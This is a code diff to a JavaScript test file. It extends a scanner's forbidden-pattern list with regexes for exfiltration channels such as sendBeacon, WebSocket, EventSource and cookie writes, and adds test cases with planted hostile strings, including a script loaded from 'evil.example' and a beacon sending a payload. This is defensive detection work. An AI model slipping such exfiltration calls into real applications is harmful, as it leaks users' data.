@@ -13,6 +13,14 @@ const FORBIDDEN = [
   ['javascript: url', /["'`]javascript\s*:/i],
   ['remote script or stylesheet', /<(?:script|link)[^>]+(?:src|href)\s*=\s*["']https?:/i],
   ['event handler via setAttribute', /setAttribute\s*\(\s*['"]on/i],
+  // Telemetry / exfiltration channels: the app has none and must never gain one.
+  ['beacon', /\bsendBeacon\b/],
+  ['websocket', /new\s+WebSocket\s*\(/],
+  ['event source', /new\s+EventSource\s*\(/],
+  ['service worker', /serviceWorker\s*\.\s*register\s*\(/],
+  ['indexed db', /\bindexedDB\b/],
+  ['cookie write', /document\s*\.\s*cookie\s*=/],
+  ['geolocation', /navigator\s*\.\s*geolocation\b/],
 ];
 
 function scan(text) {
@@ -61,6 +69,9 @@ test('the code guard has teeth (planted escapes are found)', () => {
   assertDeepEqual(scan('<button onclick="steal()">'), ['inline event handler:  onclick="']);
   assertDeepEqual(scan('<script src="https://evil.example/x.js"></script>'), ['remote script or stylesheet: <script src="https:']);
   assertDeepEqual(scan('location.href = "javascript:alert(1)";'), ['javascript: url: "javascript:']);
+  assertDeepEqual(scan('navigator.sendBeacon("https://x", payload);'), ['beacon: sendBeacon']);
+  assertDeepEqual(scan('const ws = new WebSocket("wss://x");'), ['websocket: new WebSocket(']);
+  assertDeepEqual(scan('document.cookie = "a=b";'), ['cookie write: document.cookie =']);
   // Clearing the container stays allowed.
   assertDeepEqual(scan("el.innerHTML = '';"), []);
 });
